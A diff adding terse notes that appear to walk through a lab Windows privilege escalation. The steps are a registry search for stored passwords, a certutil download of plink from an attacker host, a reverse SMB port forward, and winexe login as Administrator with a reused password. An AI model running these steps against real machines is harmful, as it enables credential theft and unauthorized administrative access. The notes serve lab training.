@@ -1,0 +1,36 @@
+Plink Download - [https://www.chiark.greenend.org.uk/~sgtatham/putty/latest.html](https://www.chiark.greenend.org.uk/~sgtatham/putty/latest.html)
+
+- systeminfo
+- whoami
+- net users
+- net user alfred
+- netstat -ano
+- 445 is open which is used for smb so there can be file sharing running
+- from cheatsheet use registry querry
+- reg query HKLM /f password /t REG_SZ /s
+- run windows autologin command
+- now we go password for alfred account
+- till now we know that this is an underpriviledged account but previously we saw that administrator user was present in this machine so there is a possibility that alfred can be admin user by just switching accounts or giving password. Here the password which we got can be reused for administrator account also.
+- So we will try to login to admin account via that password retrieved.
+- But we dont have any service or program like ssh running where we can test the password.
+- Also previous we saw that smb share ca be present so if we catch that request we can try logging administrator there. for this we cannot directly access 445 port for smb so we will use port forwarding. port Forwarding will forward all the request coming on one port to another port which can be later caught by kali machine. For this, plink is used.
+- search plink putty
+- download 32bit version
+- new tab
+- python -m SimpleHTTPServer 80
+- cd c:\\users\alfred
+- certutil -urlcache -f http://kaliip/plink.exe plink.exe
+- new tab
+- apt install ssh
+- gedit /etc/ssh/sshd config
+- uncomment permitRootLogin and change attribute to yes
+- service ssh restart 
+- service ssh start
+- plink.exe -l root -pw toor -R 445:127.0.0.1:445 kaliip
+- -l is for username and -pw is for password 
+- if screen gets stuck its okay. press enter and keep pressing enter until u get root kali login terminal
+-  winexe -U Administrator%password //127.0.0.1 "cmd.exe"
+- % is to separate username from password cmd is yhe command which we want to run on windows machine
+- this looks like ig fail but try pressing aenter and running command multiple times and it will succeed and give you cmd shell
+- whoami
+- enter multiple times
